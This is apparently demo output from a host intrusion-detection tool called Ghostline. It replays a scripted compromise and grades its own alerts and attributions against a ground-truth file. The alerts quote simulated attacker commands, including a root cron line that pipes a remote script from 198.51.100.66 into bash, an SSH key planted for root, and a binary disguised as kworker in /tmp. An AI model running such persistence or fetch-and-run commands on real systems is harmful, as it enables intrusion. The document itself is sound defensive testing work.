@@ -1,0 +1,66 @@
+
+[1m1/4  Build[0m
+using go1.26.0 on this machine (it fetches Go 1.26 if needed)
+built bin/ghostline (14M) and bin/grade
+
+[1m2/4  Run the demo story (about a minute)[0m
+A person "SSHes in" from 10.0.0.5 and makes 6 changes; a background job with no
+terminal plants a cron file and a disguised binary. Ghostline has to say who did what.
+....................................................
+full output: demo-output/trace.txt
+
+[1m3/4  What Ghostline reported[0m
+CRITICAL #8    Disguised process kworker: named like the kernel thread kworker but runs the program /tmp/.cache/kworker (open, 6s ago)
+               who: no human session: started outside any login
+CRITICAL #7    Process running from /tmp: /tmp/.cache/kworker (open, 6s ago)
+               who: no human session: started outside any login
+CRITICAL #6    New cron job: cron (root): * * * * * /tmp/.cache/kworker (open, 6s ago)
+               who: no human session: started outside any login
+CRITICAL #5    New SSH key: SSH key for root (ssh-ed25519 demo-key@ghostline-test) (open, 11s ago)
+               who: root over SSH from 10.0.0.5 via `mkdir -p /root/.ssh && echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl demo-key@…` at 06:25:29
+CRITICAL #4    Cron job downloads and runs code: curl -s http://198.51.100.66/x.sh | bash (open, 12s ago)
+               who: root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/cro…` at 06:25:29
+warning  #10   New app: sync-agent (open, 0s ago)
+               who: root over SSH from 10.0.0.5 via `/opt/acme/sync-agent 600 >/dev/null 2>&1 &` at 06:25:29
+warning  #9    Process running from a hidden path: /tmp/.cache/kworker (open, 6s ago)
+               who: no human session: started outside any login
+warning  #3    New cron job: cron (root): */5 * * * * curl -s http://198.51.100.66/x.sh | bash (open, 12s ago)
+               who: root over SSH from 10.0.0.5 via `mkdir -p /var/spool/cron/crontabs && echo '*/5 * * * * curl -s http://198.51.100.66/x.sh | bash' >> /var/spool/cron/cro…` at 06:25:29
+warning  #2    New listening port: python:http.server listening on tcp/8088 (all interfaces) (open, 14s ago)
+               who: root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &` at 06:25:26
+warning  #1    New app: python:http.server (open, 14s ago)
+               who: root over SSH from 10.0.0.5 via `python3 -m http.server 8088 --bind 0.0.0.0 >/dev/null 2>&1 &` at 06:25:26
+
+
+-- tamper evidence
+✓ audit log intact: 34 entries, head 34:781a2eb0a2f0271b8465b57067df6ccb56d0f9bcdd8deaff5889ec94f3f243f6, 1 anchor(s) match
+✕ audit log BROKEN at entry 19: entry was changed after it was written (hash does not match)
+audit verify exit 3
+✓ audit log intact: 34 entries, head 34:781a2eb0a2f0271b8465b57067df6ccb56d0f9bcdd8deaff5889ec94f3f243f6, 1 anchor(s) match
+
+[1m4/4  Independent grade against e2e/ground-truth.json[0m
+| change | expected | Ghostline | result |
+|---|---|---|---|
+| listener-8088: web server opens tcp/8088 | root over SSH from 10.0.0.5 via `python3 -m http.server 8088` | 1 alert(s), highest warning, attribution correct | pass |
+| web-server-app: the same web server, as a new app | root over SSH from 10.0.0.5 via `python3 -m http.server 8088` | 1 alert(s), highest warning, attribution correct | pass |
+| cron-curl-bash: root crontab gets a curl \| bash line | root over SSH from 10.0.0.5 via `crontabs/root` | 2 alert(s), highest critical, attribution correct | pass |
+| ssh-key: SSH key appended to root's authorized_keys | root over SSH from 10.0.0.5 via `authorized_keys` | 1 alert(s), highest critical, attribution correct | pass |
+| sshd-config: sshd_config port changed with sed | root over SSH from 10.0.0.5 via `sed -i 's/^#Port 22/Port 2222/'` | diff: root over SSH from 10.0.0.5 via `sed -i 's/^#Port 22/Port 2222/' /etc/ssh/sshd_config` at 06:25:29 | pass |
+| sync-agent: downloaded tool started from /opt/acme | root over SSH from 10.0.0.5 via `/opt/acme/sync-agent 600` | 1 alert(s), highest warning, attribution correct | pass |
+| planted-cron: background job with no terminal writes /etc/cron.d/sysupdate | no human session | 1 alert(s), highest critical, attribution correct | pass |
+| planted-cron-file: the same planted file, as a file change | no human session | diff: no human session: started outside any login | pass |
+| hidden-binary: /tmp/.cache/kworker runs, named like a kernel thread | no human session | 3 alert(s), highest critical, attribution correct | pass |
+
+Alerts not tied to a ground-truth change (reviewed by hand, not counted as failures):
+  none
+
+Baseline (same run, only what the server records on its own):
+  alerts raised: 0
+  human changes whose command is in root's shell history: 6 of 6 (no link to the change, no SSH source)
+  changes traced to who and from where: 0 of 9
+  file owners: root x6
+  /var/log/auth.log present: false, /var/log/wtmp present: true
+  secret values in plain text in shell history: 2
+
+GRADE ghostline: 9/9 changes correct, 0 unsafe attributions, 0 secret leaks, 0 alerts not in ground truth
+GRADE baseline:  0/9 changes traced, 0 alerts, 2 secret values in history
